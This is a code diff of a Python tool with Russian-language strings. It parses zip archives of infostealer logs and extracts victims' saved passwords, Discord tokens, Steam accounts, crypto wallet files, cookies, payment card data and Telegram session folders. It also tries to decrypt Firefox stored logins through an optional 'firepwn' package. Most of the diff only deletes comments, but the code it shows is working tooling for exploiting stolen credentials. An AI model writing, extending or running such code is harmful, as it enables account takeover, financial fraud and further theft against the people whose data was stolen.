@@ -20,13 +20,11 @@ def firefox_decrypt(key4_bytes, logins_bytes):
         from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
         from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
         from cryptography.hazmat.primitives import hashes
-        import pyasn1.codec.der.decoder as der_dec  # упрощаем: без ASN1-парсера делаем грубо
+        import pyasn1.codec.der.decoder as der_dec
     except ImportError:
         return None
-    # Полная NSS-расшифровка сложна без библиотеки; используем библиотеку 'mozilla-password-decrypt' аналогию:
-    # упрощённо: пробуем через готовый пакет, если установлен
     try:
-        from firepwn import decrypt  # опционально
+        from firepwn import decrypt
         return decrypt(key4_bytes, logins_bytes)
     except Exception:
         return None
@@ -39,13 +37,11 @@ def parse_log(data: bytes):
     except Exception:
         return out
     out["_zip"] = zf
-    # пароли
     pws = []
     for n in zf.namelist():
         if n.endswith("passwords.txt"):
             pws.append(f"📂 {n}\n" + zf.read(n).decode("utf-8", "ignore")[:3000])
     out["passwords"] = "\n\n".join(pws) if pws else "Пусто"
-    # токены Discord
     toks = []
     for n in zf.namelist():
         if n.endswith("tokens.txt"):
@@ -54,33 +50,27 @@ def parse_log(data: bytes):
                 if line and (line.startswith("mfa.") or len(line) > 50):
                     toks.append(line)
     out["discord"] = "\n".join(toks) if toks else "Токенов нет"
-    # Steam
     steam = []
     for n in zf.namelist():
         if "Steam/accounts.txt" in n:
             steam.append(zf.read(n).decode("utf-8", "ignore"))
     out["steam"] = "\n".join(steam) if steam else "Steam не найден"
-    # кошельки
     wallets = [n for n in zf.namelist() if n.startswith("Wallets/")]
     out["wallets"] = "\n".join(wallets) if wallets else "Кошельков нет"
-    # куки (первые строки)
     cks = []
     for n in zf.namelist():
         if n.endswith("cookies.txt"):
             txt = zf.read(n).decode("utf-8", "ignore")
             cks.append(f"🍪 {n}: {len(txt.splitlines())} строк")
     out["cookies"] = "\n".join(cks) if cks else "Куки нет"
-    # карты
     cards = []
     for n in zf.namelist():
         if n.endswith("cards.txt"):
             cards.append(zf.read(n).decode("utf-8", "ignore")[:1500])
     out["cards"] = "\n".join(cards) if cards else "Карт нет"
-    # info
     for n in zf.namelist():
         if n == "info.txt":
             out["info"] = zf.read(n).decode("utf-8", "ignore")[:1500]
-    # tdata
     out["tdata"] = any(n.startswith("Telegram/tdata") for n in zf.namelist())
     return out
 
